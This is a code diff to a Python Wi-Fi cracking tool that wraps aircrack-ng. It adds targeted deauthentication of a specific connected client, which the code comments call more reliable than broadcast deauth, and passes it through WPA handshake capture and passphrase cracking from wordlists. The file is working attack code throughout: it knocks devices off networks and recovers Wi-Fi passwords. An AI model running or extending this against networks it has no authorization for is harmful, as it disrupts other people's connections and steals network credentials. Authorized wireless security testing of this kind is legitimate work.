@@ -36,11 +36,18 @@ class AircrackMissing(RuntimeError):
     """Raised when the aircrack-ng suite is not installed."""
 
 
-def _deauth(bssid: str, iface: str, count: int) -> None:
-    """Send `count` deauth frames to force a client to reconnect."""
-    logger.info("Sending %d deauth frame(s) to %s", count, bssid)
-    subprocess.run(["aireplay-ng", "--deauth", str(count), "-a", bssid, iface],
-                   check=False)
+def _deauth(bssid: str, iface: str, count: int, client: str | None = None) -> None:
+    """Send `count` deauth frames to force a reconnect. A targeted deauth of an
+    associated `client` (aireplay-ng -c) is more reliable than the broadcast
+    form, which many clients ignore."""
+    cmd = ["aireplay-ng", "--deauth", str(count), "-a", bssid]
+    if client:
+        logger.info("Sending %d deauth frame(s) to client %s on %s",
+                    count, client, bssid)
+        cmd += ["-c", client]
+    else:
+        logger.info("Sending %d broadcast deauth frame(s) to %s", count, bssid)
+    subprocess.run([*cmd, iface], check=False)
 
 
 def _has_handshake(output: str, bssid: str) -> bool:
@@ -66,7 +73,8 @@ def _handshake_captured(cap: Path, bssid: str) -> bool:
     return _has_handshake(proc.stdout, bssid)
 
 
-def _capture_handshake(ap: AP, iface: str, seconds: int, deauth: int) -> Path:
+def _capture_handshake(ap: AP, iface: str, seconds: int, deauth: int,
+                       client: str | None = None) -> Path:
     """Capture up to `seconds` of traffic for one AP, optionally deauthing to
     force a handshake, and stop as soon as a usable handshake is seen. Returns
     the .cap path. Raises AircrackMissing if airodump-ng is not installed."""
@@ -85,7 +93,7 @@ def _capture_handshake(ap: AP, iface: str, seconds: int, deauth: int) -> Path:
     try:
         if deauth > 0:
             time.sleep(_DEAUTH_SETTLE_SECONDS)
-            _deauth(ap.bssid, iface, deauth)
+            _deauth(ap.bssid, iface, deauth, client)
         # Poll instead of blocking the full window: the moment the 4-way
         # handshake lands we can stop, turning a 60s wait into a few seconds.
         deadline = time.monotonic() + seconds
@@ -173,13 +181,14 @@ def _crack_stream(cap: Path, bssid: str, candidates: Iterator[str]) -> str | Non
 
 
 def audit_target(ap: AP, iface: str, source: WordSource, seconds: int,
-                 deauth: int = 0) -> str | None:
+                 deauth: int = 0, client: str | None = None) -> str | None:
     """Capture a handshake for one AP and try to crack it. `source` is a wordlist
     file path, or a factory yielding candidates to stream into aircrack-ng.
+    `client` is an associated station to deauth directly (more reliable).
 
     Returns the recovered passphrase, or None if the handshake was not cracked.
     Raises AircrackMissing if the aircrack-ng suite is not installed."""
-    cap = _capture_handshake(ap, iface, seconds, deauth)
+    cap = _capture_handshake(ap, iface, seconds, deauth, client)
     if callable(source):
         return _crack_stream(cap, ap.bssid, source())
     return _crack(cap, ap.bssid, source)
